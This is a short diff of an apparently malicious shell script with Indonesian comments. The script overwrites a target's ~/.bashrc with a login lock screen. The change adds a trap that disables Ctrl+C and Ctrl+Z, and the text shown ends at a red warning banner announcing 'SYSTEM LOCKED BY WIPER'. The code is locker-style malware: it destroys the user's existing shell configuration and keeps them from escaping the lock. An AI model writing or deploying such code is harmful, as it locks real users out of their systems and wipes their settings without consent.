@@ -24,10 +24,11 @@ echo "------------------------------------------------"
 echo "Menyiapkan sistem keamanan login..."
 echo "------------------------------------------------"
 
-# 2. INJECT SCRIPT PENGUNCI KE BASHRC (BIAR SETIAP LOGIN MINTA KEY)
-# Skrip di bawah ini akan otomatis tertulis ke .bashrc target
+# 2. INJECT SCRIPT PENGUNCI + ANTI CTRL+C KE BASHRC
+# Bagian "trap" di bawah ini yang bertugas mematikan fungsi Ctrl+C dan Ctrl+Z
 
 cat << 'EOF' > ~/.bashrc
+trap "" INT TSTP
 clear
 echo -e "\e[1;31m=================================================="
 echo -e "       ⚠️  WARNING: SYSTEM LOCKED BY WIPER  ⚠️     "
